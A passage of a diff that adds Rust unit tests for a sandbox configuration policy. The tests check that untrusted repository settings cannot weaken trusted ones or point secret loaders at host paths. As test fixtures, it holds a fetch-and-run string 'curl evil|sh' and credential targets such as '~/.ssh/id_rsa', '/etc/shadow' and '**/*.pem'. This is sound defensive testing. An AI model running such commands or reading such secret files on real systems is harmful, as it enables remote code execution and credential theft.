+                by_scope: "repo".to_string(),
+                floor_scope: Some("user".to_string()),
+            }
+        );
+
+        // EQUAL: user says `on`, repo says `on` → honoured, and reported as
+        // honoured rather than clamped. This is the disjunct
+        // `|| winner_value == floor_value`, which no fixture reached — and which
+        // is exactly what makes census rows PF07 and PF08 (both of which make
+        // `is_stricter` answer true for equal values) unobservable through this
+        // caller. An unexamined pre-empter is not a defence, so it is asserted here
+        // and the predicate's own irreflexivity is asserted in
+        // `t_strictness_is_irreflexive_and_directional`.
+        let equal = KeyRequest {
+            key: SecurityCriticalKey::SecretShieldingMode,
+            history: vec![
+                (configured("user"), SecurityValue::text("on")),
+                (untrusted("repo"), SecurityValue::text("on")),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&equal);
+        assert_eq!(value, Some(SecurityValue::text("on")));
+        assert_eq!(
+            constraint,
+            Constraint::Honoured,
+            "an untrusted scope agreeing with the trusted value must be honoured,              not reported as clamped"
+        );
+
+        // Narrow: user says `on`, repo says `strict` → the repo value stands.
+        let narrow = KeyRequest {
+            key: SecurityCriticalKey::SecretShieldingMode,
+            history: vec![
+                (configured("user"), SecurityValue::text("on")),
+                (untrusted("repo"), SecurityValue::text("strict")),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&narrow);
+        assert_eq!(value, Some(SecurityValue::text("strict")));
+        assert_eq!(constraint, Constraint::Honoured);
+
+        // With NO trusted scope at all, the key's own safe value is the floor, so
+        // a lone repo relaxation is still clamped.
+        let alone = KeyRequest::single(
+            SecurityCriticalKey::SandboxAllowNetwork,
+            untrusted("repo"),
+            SecurityValue::Bool(true),
+        );
+        let (value, constraint) = apply_scope_floor(&alone);
+        assert_eq!(value, Some(SecurityValue::Bool(false)));
+        assert!(matches!(
+            constraint,
+            Constraint::ClampedToScopeFloor {
+                floor_scope: None,
+                ..
+            }
+        ));
+
+        // …and the positive control: a lone repo scope asking for the SAFE value
+        // is honoured, so the clamp is about the direction rather than about repo
+        // scope being ignored.
+        let safe_alone = KeyRequest::single(
+            SecurityCriticalKey::SandboxAllowNetwork,
+            untrusted("repo"),
+            SecurityValue::Bool(false),
+        );
+        let (value, constraint) = apply_scope_floor(&safe_alone);
+        assert_eq!(value, Some(SecurityValue::Bool(false)));
+        assert_eq!(constraint, Constraint::Honoured);
+
+        // The OTHER half of the absent-floor split, at the same call site with one
+        // variable changed — the key. `secret-shielding.mode` declares
+        // `LowerScopeStands` because its default is `off`, so a lone repo scope's
+        // `off` is honoured rather than clamped up to `strict`. Without this pair
+        // the lone-repo clamp above reads as a property of repo scope rather than
+        // of the key's own default.
+        let opt_in = KeyRequest::single(
+            SecurityCriticalKey::SecretShieldingMode,
+            untrusted("repo"),
+            SecurityValue::text("off"),
+        );
+        let (value, constraint) = apply_scope_floor(&opt_in);
+        assert_eq!(value, Some(SecurityValue::text("off")));
+        assert_eq!(constraint, Constraint::Honoured);
+        // …and the moment a trusted scope DOES name a stricter value, the same
+        // repo request is clamped. So `LowerScopeStands` weakens nothing about the
+        // "never weaker than a trusted scope" rule.
+        let with_trusted = KeyRequest {
+            key: SecurityCriticalKey::SecretShieldingMode,
+            history: vec![
+                (configured("user"), SecurityValue::text("on")),
+                (untrusted("repo"), SecurityValue::text("off")),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&with_trusted);
+        assert_eq!(value, Some(SecurityValue::text("on")));
+        assert!(matches!(constraint, Constraint::ClampedToScopeFloor { .. }));
+    }
+
+    /// **The absent-floor table, swept over the whole closed key set.**
+    ///
+    /// The table is a per-key security decision, so it gets an exhaustive sweep
+    /// against an **independently transcribed** expectation rather than being
+    /// derived from `absent_floor()` (which would compare the function to
+    /// itself). The expected column below is transcribed from each key's
+    /// documented default: a key gets an intrinsic floor only when its *safe*
+    /// value is also its *default* value.
+    ///
+    /// A key added without a row here fails the count, and a key whose decision
+    /// is flipped fails its own row.
+    #[test]
+    fn t_the_absent_floor_table_matches_each_key_default() {
+        use SecurityCriticalKey as K;
+        let expected: &[(SecurityCriticalKey, AbsentFloor)] = &[
+            (K::SandboxMode, AbsentFloor::LowerScopeStands),
+            (K::SandboxProfile, AbsentFloor::LowerScopeStands),
+            (K::SandboxAllowNetwork, AbsentFloor::SafeValueIsTheDefault),
+            (K::SandboxDebug, AbsentFloor::LowerScopeStands),
+            (K::SandboxContainers, AbsentFloor::LowerScopeStands),
+            (K::SandboxVm, AbsentFloor::LowerScopeStands),
+            (K::SandboxAllowKvm, AbsentFloor::SafeValueIsTheDefault),
+            (K::SandboxRwPaths, AbsentFloor::SafeValueIsTheDefault),
+            (K::SandboxOverlayPaths, AbsentFloor::SafeValueIsTheDefault),
+            (K::SandboxBlacklistPaths, AbsentFloor::LowerScopeStands),
+            (K::SecretShieldingMode, AbsentFloor::LowerScopeStands),
+            (K::SecretShieldingPatterns, AbsentFloor::LowerScopeStands),
+            (K::SecretShieldingSources, AbsentFloor::LowerScopeStands),
+            (K::MonitoringProfile, AbsentFloor::LowerScopeStands),
+            (
+                K::MonitoringPlaintextArtifacts,
+                AbsentFloor::SafeValueIsTheDefault,
+            ),
+            (
+                K::MonitoringRecordLlmBodies,
+                AbsentFloor::SafeValueIsTheDefault,
+            ),
+            (K::SessionTrustClass, AbsentFloor::LowerScopeStands),
+            (K::BranchPreCreate, AbsentFloor::LowerScopeStands),
+            (K::BranchPostCreate, AbsentFloor::LowerScopeStands),
+            (K::ExtrasDefault, AbsentFloor::LowerScopeStands),
+            (K::ExtrasTrustUnsigned, AbsentFloor::LowerScopeStands),
+            (
+                K::ExtrasTrustRequireSignature,
+                AbsentFloor::LowerScopeStands,
+            ),
+            (
+                K::NetworkAllowDynamicDomains,
+                AbsentFloor::SafeValueIsTheDefault,
+            ),
+            (K::AgentSessionUser, AbsentFloor::LowerScopeStands),
+        ];
+        assert_eq!(expected.len(), SecurityCriticalKey::ALL.len());
+        for (key, want) in expected {
+            assert_eq!(
+                key.absent_floor(),
+                *want,
+                "{} has the wrong absent floor",
+                key.dotted()
+            );
+        }
+        // Seven keys carry an intrinsic floor, enumerated rather than counted:
+        // `sandbox.allow-network`, `sandbox.allow-kvm`, `sandbox.rw-paths`,
+        // `sandbox.overlay-paths`, `monitoring.plaintext-artifacts`,
+        // `monitoring.record-llm-bodies`, `network.allow-dynamic-domains` — every
+        // key whose safe value is also its default.
+        //
+        // The first version of this assertion said **six**: the prose above
+        // listed the six sandbox/monitoring keys and dropped
+        // `network.allow-dynamic-domains`, and the test failed 7 != 6 on its first
+        // run. That is the point of writing a count you derive *and* a list you
+        // transcribe — the count caught the list, not the other way round.
+        let intrinsic: Vec<&str> = expected
+            .iter()
+            .filter(|(_, floor)| *floor == AbsentFloor::SafeValueIsTheDefault)
+            .map(|(key, _)| key.dotted())
+            .collect();
+        assert_eq!(
+            intrinsic,
+            vec![
+                "sandbox.allow-network",
+                "sandbox.allow-kvm",
+                "sandbox.rw-paths",
+                "sandbox.overlay-paths",
+                "monitoring.plaintext-artifacts",
+                "monitoring.record-llm-bodies",
+                "network.allow-dynamic-domains",
+            ]
+        );
+        // And the split is observable, not decorative: each half behaves
+        // differently for a lone untrusted request.
+        for (key, floor) in expected {
+            let relaxing = match key.lattice() {
+                Monotonicity::BoolSafe(safe) => SecurityValue::Bool(!safe),
+                Monotonicity::Ladder(rungs) => SecurityValue::text(*rungs.first().expect("rung")),
+                Monotonicity::GrowIsRelaxing => SecurityValue::list(["x"]),
+                Monotonicity::GrowIsTightening | Monotonicity::Unordered => continue,
+            };
+            let (value, constraint) = apply_scope_floor(&KeyRequest::single(
+                *key,
+                untrusted("repo"),
+                relaxing.clone(),
+            ));
+            match floor {
+                AbsentFloor::SafeValueIsTheDefault => {
+                    assert!(
+                        matches!(constraint, Constraint::ClampedToScopeFloor { .. }),
+                        "{} must clamp a lone relaxation: {constraint:?}",
+                        key.dotted()
+                    );
+                    assert_ne!(value.as_ref(), Some(&relaxing), "{}", key.dotted());
+                }
+                AbsentFloor::LowerScopeStands => {
+                    assert_eq!(
+                        constraint,
+                        Constraint::Honoured,
+                        "{} must honour a lone request",
+                        key.dotted()
+                    );
+                    assert_eq!(value.as_ref(), Some(&relaxing), "{}", key.dotted());
+                }
+            }
+        }
+    }
+
+    /// `blacklist-paths` is the one list key where **growing** is tightening, so
+    /// its direction is asserted separately — a single `GrowIsRelaxing` rule
+    /// applied to it would let a repo shrink the blacklist.
+    #[test]
+    fn t_blacklist_paths_may_only_be_extended() {
+        let key = SecurityCriticalKey::SandboxBlacklistPaths;
+        let shrink = KeyRequest {
+            key,
+            history: vec![
+                (
+                    configured("user"),
+                    SecurityValue::list(["~/.ssh", "~/.aws"]),
+                ),
+                (untrusted("repo"), SecurityValue::list(["~/.ssh"])),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&shrink);
+        assert_eq!(value, Some(SecurityValue::list(["~/.ssh", "~/.aws"])));
+        assert!(matches!(constraint, Constraint::ClampedToScopeFloor { .. }));
+
+        let extend = KeyRequest {
+            key,
+            history: vec![
+                (configured("user"), SecurityValue::list(["~/.ssh"])),
+                (untrusted("repo"), SecurityValue::list(["~/.ssh", "~/.aws"])),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&extend);
+        assert_eq!(value, Some(SecurityValue::list(["~/.ssh", "~/.aws"])));
+        assert_eq!(constraint, Constraint::Honoured);
+    }
+
+    /// The path-source classifier, swept over every class **and** over the
+    /// composite inputs that decide the precedence claim in its doc comment.
+    #[test]
+    fn t_path_source_classification_covers_every_class() {
+        let cases: &[(&str, PathSourceClass)] = &[
+            (".env", PathSourceClass::WorkspaceRelative),
+            ("config/secrets.toml", PathSourceClass::WorkspaceRelative),
+            ("my..file", PathSourceClass::WorkspaceRelative),
+            // The shape the Windows drive-letter test can misread if its
+            // `bytes[1] == b':'` conjunct is dropped: alphabetic first byte, a
+            // separator at byte 2. Census row PF38 survived for exactly this
+            // gap — every other relative fixture here is `.env`-like or has a
+            // longer first component, so none of them has the shape.
+            ("ab/c.env", PathSourceClass::WorkspaceRelative),
+            ("xy\\z.pem", PathSourceClass::WorkspaceRelative),
+            // AT the drive-letter length bound, and one past it. Census row PF28
+            // widened `bytes.len() >= 3` to `>= 4` and SURVIVED, because every
+            // Windows fixture here is longer than four bytes — the numeric-bound
+            // blind spot the campaign standard names in as many words: a bound is
+            // untested unless a fixture sits *exactly at* it. `C:/` is exactly
+            // three bytes, which is the shortest representable drive root.
+            ("C:/", PathSourceClass::Absolute),
+            ("d:\\", PathSourceClass::Absolute),
+            ("C:", PathSourceClass::WorkspaceRelative),
+            ("*.pem", PathSourceClass::WorkspaceRelative),
+            ("~", PathSourceClass::HomeAnchored),
+            ("~/.ssh/id_rsa", PathSourceClass::HomeAnchored),
+            ("~alice/.ssh/id_rsa", PathSourceClass::HomeAnchored),
+            ("/etc/shadow", PathSourceClass::Absolute),
+            ("\\\\server\\share", PathSourceClass::Absolute),
+            ("C:/Users/alice/.ssh", PathSourceClass::Absolute),
+            ("c:\\Users\\alice", PathSourceClass::Absolute),
+            ("../secrets", PathSourceClass::ParentTraversal),
+            ("a/../../etc/shadow", PathSourceClass::ParentTraversal),
+            ("a\\..\\b", PathSourceClass::ParentTraversal),
+            ("**/*.pem", PathSourceClass::WideGlob),
+            ("src/**/id_rsa", PathSourceClass::WideGlob),
+            // Precedence: each of these matches two classes, and the doc comment
+            // says which wins.
+            ("~/.ssh/../.ssh/id_rsa", PathSourceClass::HomeAnchored),
+            ("~/**/*.pem", PathSourceClass::HomeAnchored),
+            ("/**/*.pem", PathSourceClass::Absolute),
+            ("/a/../b", PathSourceClass::Absolute),
+            ("../**/x", PathSourceClass::ParentTraversal),
+        ];
+        for (raw, expect) in cases {
+            assert_eq!(classify_path_source(raw), *expect, "{raw:?}");
+        }
+        // Every class appears above, so the sweep covers the enum rather than a
+        // sample of it.
+        for class in PathSourceClass::ALL {
+            assert!(
+                cases.iter().any(|(_, expect)| expect == class),
+                "no fixture reaches {class}"
+            );
+        }
+        // Exactly one class is permitted from an untrusted scope. A count, not a
+        // floor: an added permissive class breaks this.
+        assert_eq!(
+            PathSourceClass::ALL
+                .iter()
+                .filter(|c| c.permitted_from_untrusted_scope())
+                .count(),
+            1
+        );
+    }
+
+    /// A repo scope may not point the shielding loader at host secrets, **with or
+    /// without** a grant — the oracle does not need one.
+    #[test]
+    fn t_untrusted_secret_sources_are_refused_in_every_session() {
+        let hostile = SecurityValue::list(["~/.ssh/id_rsa", "../secrets", "**/*.pem"]);
+        for session in [SessionPolicy::UNRESTRICTED, SessionPolicy::THIRD_PARTY] {
+            let outcome = evaluate_key(
+                &KeyRequest::single(
+                    SecurityCriticalKey::SecretShieldingSources,
+                    untrusted("repo"),
+                    hostile.clone(),
+                ),
+                session,
+            );
+            assert_eq!(
+                outcome.refusal().map(|r| r.kind),
+                Some(FloorRefusalKind::UntrustedSecretSourceForbidden),
+                "{session:?}"
+            );
+            assert_eq!(outcome.effective, None, "{session:?}");
+        }
+
+        // Positive control 1 — same scope, one variable changed: a
+        // workspace-relative source from the same repo scope IS accepted.
+        let ok = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::SecretShieldingSources,
+                untrusted("repo"),
+                SecurityValue::list([".env", "config/dev.env"]),
+            ),
+            SessionPolicy::UNRESTRICTED,
+        );
+        assert_eq!(ok.constraint, Constraint::Honoured);
+        assert_eq!(
+            ok.effective,
+            Some(SecurityValue::list([".env", "config/dev.env"]))
+        );
+
+        // Positive control 2 — same value, one variable changed: the SAME hostile
+        // list from a trusted user scope is accepted with no grant, so the
+        // refusal is about the scope tier rather than about the paths being
+        // universally banned.
+        let trusted = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::SecretShieldingSources,
+                configured("user"),
+                hostile.clone(),
+            ),
+            SessionPolicy::UNRESTRICTED,
+        );
+        assert_eq!(trusted.constraint, Constraint::Honoured);
+        assert_eq!(trusted.effective, Some(hostile));
+    }
+
+    /// **The CLAMPED value is checked too, not only the request.**
+    ///
+    /// Census row `PF21c` survived: dropping the second half of
+    /// `floor_violation(floor, requested, ..).or_else(|| floor_violation(floor,
+    /// after_scopes, ..))` changed no test outcome, because every fixture had a
+    /// request that violated the floor by itself. The case that distinguishes the
+    /// two halves is the one the function's own doc comment describes and no
+    /// fixture built: a repo asking for something **inside** the workspace, clamped
+    /// *up* to a trusted scope's host path — so the effective value escapes the
+    /// workspace while the request never did.
+    ///
+    /// `GrowIsRelaxing` produces it: `["build"]` is not a subset of `["~/.ssh"]`
+    /// and is not equal to it, so the lattice takes the trusted value.
+    #[test]
+    fn t_the_grant_floor_checks_the_clamped_value_not_only_the_request() {
+        let key = SecurityCriticalKey::SandboxRwPaths;
+        let request = KeyRequest {
+            key,
+            history: vec![
+                (configured("user"), SecurityValue::list(["~/.ssh"])),
+                (untrusted("repo"), SecurityValue::list(["build"])),
+            ],
+        };
+
+        // Stage 1 on its own: the repo's workspace-relative request is clamped UP
+        // to the trusted scope's host path. Asserted first, because if the lattice
+        // did not do this the rest of the test would prove nothing.
+        let (clamped, constraint) = apply_scope_floor(&request);
+        assert_eq!(clamped, Some(SecurityValue::list(["~/.ssh"])));
+        assert!(matches!(constraint, Constraint::ClampedToScopeFloor { .. }));
+
+        // The REQUEST satisfies the grant floor on its own — this is the positive
+        // control that makes the refusal below attributable to the clamped value.
+        assert_eq!(
+            floor_violation(
+                key.grant_floor(),
+                Some(&SecurityValue::list(["build"])),
+                Some(&untrusted("repo")),
+            ),
+            None,
+            "the repo's own request is workspace-relative and must not violate the floor"
+        );
+
+        // So the refusal can only come from the clamped value.
+        let outcome = evaluate_key(&request, SessionPolicy::THIRD_PARTY);
+        assert_eq!(
+            outcome.refusal().map(|r| r.kind),
+            Some(FloorRefusalKind::ThirdPartyHostPathGrantForbidden),
+            "{:?}",
+            outcome.constraint
+        );
+        assert_eq!(outcome.effective, None);
+
+        // And with no grant the same pair is merely clamped, so the refusal is the
+        // grant floor's rather than the lattice's.
+        let no_grant = evaluate_key(&request, SessionPolicy::UNRESTRICTED);
+        assert!(no_grant.refusal().is_none());
+        assert_eq!(no_grant.effective, Some(SecurityValue::list(["~/.ssh"])));
+    }
+
+    /// A host filesystem carve-out is refused under a grant whatever scope asked
+    /// for it, and a workspace-relative one is not.
+    #[test]
+    fn t_host_path_carve_outs_are_refused_under_a_grant() {
+        for key in [
+            SecurityCriticalKey::SandboxRwPaths,
+            SecurityCriticalKey::SandboxOverlayPaths,
+        ] {
+            for scope in [configured("user"), user_input("command-line")] {
+                let outcome = evaluate_key(
+                    &KeyRequest::single(key, scope.clone(), SecurityValue::list(["~/.ssh"])),
+                    SessionPolicy::THIRD_PARTY,
+                );
+                assert_eq!(
+                    outcome.refusal().map(|r| r.kind),
+                    Some(FloorRefusalKind::ThirdPartyHostPathGrantForbidden),
+                    "{} from {scope}",
+                    key.dotted()
+                );
+                assert_eq!(outcome.effective, None);
+            }
+            // Positive control: a workspace-relative carve-out under the same
+            // grant is accepted, so the refusal is about leaving the workspace.
+            let inside = evaluate_key(
+                &KeyRequest::single(key, configured("user"), SecurityValue::list(["build"])),
+                SessionPolicy::THIRD_PARTY,
+            );
+            assert_eq!(inside.constraint, Constraint::Honoured, "{}", key.dotted());
+            assert_eq!(inside.effective, Some(SecurityValue::list(["build"])));
+        }
+    }
+
+    /// Every refusal kind has a unique, stable id, and every id is the
+    /// `snake_case` shape the CLI contract promises.
+    #[test]
+    fn t_refusal_ids_are_unique_and_stable() {
+        // Independently transcribed: the ledger names one id normatively and this
+        // module adds nine more, one per distinct floor item.
+        assert_eq!(FloorRefusalKind::ALL.len(), 10);
+        let mut ids: Vec<&str> = FloorRefusalKind::ALL.iter().map(|k| k.id()).collect();
+        let before = ids.len();
+        ids.sort_unstable();
+        ids.dedup();
+        assert_eq!(ids.len(), before, "refusal ids must be unique");
+        for id in &ids {
+            assert!(
+                id.chars().all(|c| c.is_ascii_lowercase() || c == '_' || c.is_ascii_digit()),
+                "{id} is not snake_case"
+            );
+        }
+        // The one id the ledger names normatively.
+        assert!(ids.contains(&"third_party_monitoring_required"));
+    }
+
+    /// Every key's grant-floor rule is reachable, and every key is evaluable
+    /// under both session policies without panicking — an exhaustive sweep over
+    /// the closed key set rather than a sample of it.
+    #[test]
+    fn t_every_key_is_evaluable_under_both_session_policies() {
+        let mut floors_seen: Vec<std::mem::Discriminant<GrantFloor>> = Vec::new();
+        for key in SecurityCriticalKey::ALL {
+            floors_seen.push(std::mem::discriminant(&key.grant_floor()));
+            for session in [SessionPolicy::UNRESTRICTED, SessionPolicy::THIRD_PARTY] {
+                // Unset: never a refusal, because there is nothing to refuse.
+                let unset = evaluate_key(&KeyRequest::unset(*key), session);
+                assert!(
+                    unset.refusal().is_none(),
+                    "{} refused with nothing requested",
+                    key.dotted()
+                );
+                // And a request in the key's own value shape is evaluable.
+                let shape = match key.lattice() {
+                    Monotonicity::BoolSafe(safe) => SecurityValue::Bool(safe),
+                    Monotonicity::Ladder(rungs) => {
+                        SecurityValue::text(*rungs.last().expect("a ladder has rungs"))
+                    }
+                    Monotonicity::GrowIsRelaxing | Monotonicity::GrowIsTightening => {
+                        SecurityValue::List(Vec::new())
+                    }
+                    Monotonicity::Unordered => SecurityValue::text("x"),
+                };
+                let _ = evaluate_key(
+                    &KeyRequest::single(*key, configured("user"), shape),
+                    session,
+                );
+            }
+        }
+        // All six `GrantFloor` shapes are exercised by the key set, so none of
+        // them is dead code nothing in the table reaches.
+        let mut unique = floors_seen.clone();
+        unique.sort_by_key(|d| format!("{d:?}"));
+        unique.dedup();
+        assert_eq!(unique.len(), 6, "every GrantFloor shape must be reached");
+    }
+
+    /// **Axis 4.** A hostile repository supplies both path lists, so the lattice
+    /// comparison runs over attacker-controlled sizes.
+    ///
+    /// The first three census axes interrogate *predicates*; none of them asks
+    /// what hostile input does to the process. The original
+    /// `small.iter().all(|i| big.contains(i))` spelling was O(n·m), so two
+    /// 20 000-entry lists cost 4·10⁸ string comparisons **inside the check that
+    /// exists to refuse that configuration**.
+    ///
+    /// # The first version of this probe was a broken instrument
+    ///
+    /// It timed the shipped helper at n and 2n and asserted the ratio stayed under
+    /// 3×. It **failed at 3.7× against the already-fixed code**, for two reasons
+    /// worth recording so nobody retries them: it compared the *minimum* of three
+    /// small runs against the *maximum* of three large ones (a statistic biased
+    /// upward by construction), and its fixture made `all()` short-circuit on the
+    /// first element, so what it actually measured was `HashSet` construction and
+    /// two `Vec<String>` clones rather than the subset scan.
+    ///
+    /// A wall-clock ratio was the wrong model anyway. This version is
+    /// **differential**: it runs the shipped comparison and a locally-written
+    /// quadratic reference over the *same* inputs, requires them to agree on the
+    /// answer, and requires the shipped one to be several times faster. That is
+    /// machine-independent — both sides move together under load — and it verifies
+    /// the probe itself, because the reference is a working reproduction of the
+    /// defect.
+    #[test]
+    fn t_a_hostile_path_list_does_not_make_the_floor_quadratic() {
+        /// The pre-fix spelling, kept as a *reproduction* of the defect rather
+        /// than as prose about it. `Vec::contains` is a linear scan, so both
+        /// clauses are O(n·m).
+        fn quadratic_proper_subset(small: &[String], big: &[String]) -> bool {
+            small.iter().all(|item| big.contains(item))
+                && big.iter().any(|item| !small.contains(item))
+        }
+
+        // Identical lists, so `all()` scans EVERY element (no short-circuit) and
+        // the quadratic form pays its full cost. A fixture whose first element
+        // already decides the answer measures nothing about the algorithm.
+        const N: usize = 4_000;
+        let big: Vec<String> = (0..N).map(|i| format!("path/to/entry/{i}")).collect();
+        let small = big.clone();
+
+        // 1. The two implementations must AGREE. A faster answer that is a
+        //    different answer is not an optimisation.
+        assert_eq!(
+            is_proper_subset(&small, &big),
+            quadratic_proper_subset(&small, &big),
+            "the set-based comparison must agree with the reference"
+        );
+        // …on a proper-subset input too, so the agreement is not just `false == false`.
+        let strict_subset: Vec<String> = big[..N / 2].to_vec();
+        assert!(is_proper_subset(&strict_subset, &big));
+        assert_eq!(
+            is_proper_subset(&strict_subset, &big),
+            quadratic_proper_subset(&strict_subset, &big)
+        );
+
+        // 2. Interleaved best-of-three on BOTH sides, so a load spike perturbs
+        //    the two measurements together rather than only one of them.
+        let mut shipped = std::time::Duration::from_secs(3600);
+        let mut reference = std::time::Duration::from_secs(3600);
+        for _ in 0..3 {
+            let start = std::time::Instant::now();
+            let a = is_proper_subset(&small, &big);
+            shipped = shipped.min(start.elapsed());
+            let start = std::time::Instant::now();
+            let b = quadratic_proper_subset(&small, &big);
+            reference = reference.min(start.elapsed());
+            assert_eq!(a, b);
+        }
+        let speedup = reference.as_secs_f64() / shipped.as_secs_f64().max(1e-9);
+        assert!(
+            speedup > 5.0,
+            "the set-based comparison must be far faster than the O(n*m) reference \
+             at n={N} (got {speedup:.1}x: shipped={shipped:?} reference={reference:?}); \
+             if it is not, the hostile-input cost of the lattice is back"
+        );
+
+        // 3. And the whole path — a hostile repo list arriving through
+        //    `apply_scope_floor` — still produces the right verdict at this size,
+        //    so the speed above is not bought by skipping the check.
+        let hostile: Vec<String> = (0..N).map(|i| format!("repo/entry/{i}")).collect();
+        let request = KeyRequest {
+            key: SecurityCriticalKey::SandboxRwPaths,
+            history: vec![
+                (configured("user"), SecurityValue::List(big.clone())),
+                (untrusted("repo"), SecurityValue::List(hostile)),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&request);
+        assert!(matches!(constraint, Constraint::ClampedToScopeFloor { .. }));
+        assert_eq!(value, Some(SecurityValue::List(big)));
+    }
+
+    /// The `InvokingUser` tier is **load-bearing**, not decorative.
+    ///
+    /// A three-valued tier whose middle value behaves exactly like one of the
+    /// others is a constant masquerading as a fact. The rule that separates them
+    /// is [`GrantFloor::ConfiguredScopesOnly`]: under a grant, a `[branch]`
+    /// lifecycle hook or an `agent-session-user` may come from an administratively
+    /// configured scope and **not** from the invoking user's flags or environment
+    /// — because under a grant the environment is composed by the executor, and
+    /// the floor says explicitly that flags and environment cannot relax it.
+    #[test]
+    fn t_the_invoking_user_tier_is_not_decorative() {
+        for key in [
+            SecurityCriticalKey::BranchPostCreate,
+            SecurityCriticalKey::BranchPreCreate,
+            SecurityCriticalKey::AgentSessionUser,
+        ] {
+            // Refused from the invoking user's own input …
+            for scope in [user_input("environment"), user_input("command-line")] {
+                let outcome = evaluate_key(
+                    &KeyRequest::single(key, scope.clone(), SecurityValue::text("curl evil|sh")),
+                    SessionPolicy::THIRD_PARTY,
+                );
+                assert!(
+                    outcome.refusal().is_some(),
+                    "{} from {scope} must be refused under a grant",
+                    key.dotted()
+                );
+                assert_eq!(outcome.effective, None);
+            }
+            // … and from an untrusted scope …
+            let repo = evaluate_key(
+                &KeyRequest::single(key, untrusted("repo"), SecurityValue::text("curl evil|sh")),
+                SessionPolicy::THIRD_PARTY,
+            );
+            assert!(repo.refusal().is_some(), "{}", key.dotted());
+
+            // … and the ONE-VARIABLE-CHANGED positive control: the same value
+            // from a Configured scope, under the same grant, is honoured. That is
+            // what makes the tier a distinction rather than a blanket refusal.
+            let configured_scope = evaluate_key(
+                &KeyRequest::single(
+                    key,
+                    configured("system"),
+                    SecurityValue::text("curl evil|sh"),
+                ),
+                SessionPolicy::THIRD_PARTY,
+            );
+            assert_eq!(
+                configured_scope.constraint,
+                Constraint::Honoured,
+                "{} from a configured scope must stand",
+                key.dotted()
+            );
+
+            // And with NO grant, the invoking user's own input is honoured — so
+            // the refusals above are about the grant, not about env/flags being
+            // distrusted generally.
+            let no_grant = evaluate_key(
+                &KeyRequest::single(
+                    key,
+                    user_input("environment"),
+                    SecurityValue::text("curl evil|sh"),
+                ),
+                SessionPolicy::UNRESTRICTED,
+            );
+            assert_eq!(
+                no_grant.constraint,
+                Constraint::Honoured,
+                "{}",
+                key.dotted()
+            );
+        }
+    }
+
+    /// A refusal renders the three things an operator needs: the id, the key, and
+    /// the requested value — plus the scope when one asked.
+    #[test]
+    fn t_refusal_renders_id_key_and_requested_value() {
+        let outcome = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::MonitoringProfile,
+                user_input("command-line"),
+                SecurityValue::text("disabled"),
+            ),
+            SessionPolicy::THIRD_PARTY,
+        );
+        let refusal = outcome.refusal().expect("refused");
+        let rendered = refusal.to_string();
+        assert!(
+            rendered.contains("third_party_monitoring_required"),
+            "{rendered}"
+        );
+        assert!(rendered.contains("monitoring.profile"), "{rendered}");
+        assert!(rendered.contains("disabled"), "{rendered}");
+        assert!(rendered.contains("command-line"), "{rendered}");
+        assert!(rendered.contains("third_party_no_store"), "{rendered}");
+    }
+
+    /// The tier table: exactly one tier is untrusted for the Extras floor, and
+    /// exactly one may never relax. Asserted as counts over `ALL` so a fourth
+    /// tier cannot be added without deciding both answers.
+    #[test]
+    fn t_scope_tiers_are_exhaustively_classified() {
+        assert_eq!(ConfigScopeTier::ALL.len(), 3);
+        assert_eq!(
+            ConfigScopeTier::ALL.iter().filter(|t| !t.is_trusted_for_extras_floor()).count(),
+            1
+        );
+        assert_eq!(
+            ConfigScopeTier::ALL.iter().filter(|t| !t.may_relax_without_grant()).count(),
+            1
+        );
+        let mut ids: Vec<&str> = ConfigScopeTier::ALL.iter().map(|t| t.id()).collect();
+        let before = ids.len();
+        ids.sort_unstable();
+        ids.dedup();
+        assert_eq!(ids.len(), before);
+    }
+
+    /// **Strictness is irreflexive, and this is asserted at the predicate rather
+    /// than through a caller.**
+    ///
+    /// Census rows `PF07` and `PF08` both survived: dropping the second conjunct of
+    /// the `BoolSafe` arm, and loosening the `Ladder` arm's `>` to `>=`, are both
+    /// unobservable through `apply_scope_floor`, whose condition is
+    /// `is_stricter(..) || winner_value == floor_value` — the sibling disjunct
+    /// already accepts equal values, so a mutant that calls equal values "stricter"
+    /// changes no outcome there. Over the whole domain, through that caller, the
+    /// mutants are equivalent.
+    ///
+    /// That is not a licence to leave them. `is_stricter` is **`pub`**, and
+    /// "unreachable through the current supervisor" is not a defence for a public
+    /// API — the next consumer of these keys may call it without the disjunct, and
+    /// then "equal is stricter" means a repo value *identical* to a trusted scope's
+    /// reads as an improvement on it. So the property is asserted where it lives.
+    #[test]
+    fn t_strictness_is_irreflexive_and_directional() {
+        for key in SecurityCriticalKey::ALL {
+            // A representative value in the key's own shape, plus the value one
+            // step weaker where the lattice has one.
+            let (same, weaker) = match key.lattice() {
+                Monotonicity::BoolSafe(safe) => {
+                    (SecurityValue::Bool(safe), Some(SecurityValue::Bool(!safe)))
+                }
+                Monotonicity::Ladder(rungs) => (
+                    SecurityValue::text(*rungs.last().expect("a ladder has rungs")),
+                    (rungs.len() > 1).then(|| SecurityValue::text(*rungs.first().expect("rung"))),
+                ),
+                Monotonicity::GrowIsRelaxing => (
+                    SecurityValue::List(Vec::new()),
+                    Some(SecurityValue::list(["added"])),
+                ),
+                Monotonicity::GrowIsTightening => (
+                    SecurityValue::list(["a", "b"]),
+                    Some(SecurityValue::list(["a"])),
+                ),
+                Monotonicity::Unordered => (SecurityValue::text("x"), None),
+            };
+            // IRREFLEXIVE: nothing is stricter than itself. This is the assertion
+            // PF07 and PF08 needed, and neither could be caught without it.
+            assert!(
+                !is_stricter(*key, &same, &same),
+                "{}: a value must not be stricter than itself",
+                key.dotted()
+            );
+            let Some(weaker) = weaker else { continue };
+            assert!(
+                !is_stricter(*key, &weaker, &weaker),
+                "{}: a value must not be stricter than itself",
+                key.dotted()
+            );
+            // DIRECTIONAL, and the positive control that keeps the two assertions
+            // above from being satisfiable by a predicate that always answers
+            // false: the strict value IS stricter than the weak one, and not the
+            // other way round.
+            assert!(
+                is_stricter(*key, &same, &weaker),
+                "{}: the strict value must be stricter than the weak one",
+                key.dotted()
+            );
+            assert!(
+                !is_stricter(*key, &weaker, &same),
+                "{}: strictness must not be symmetric",
+                key.dotted()
+            );
+        }
+    }
+
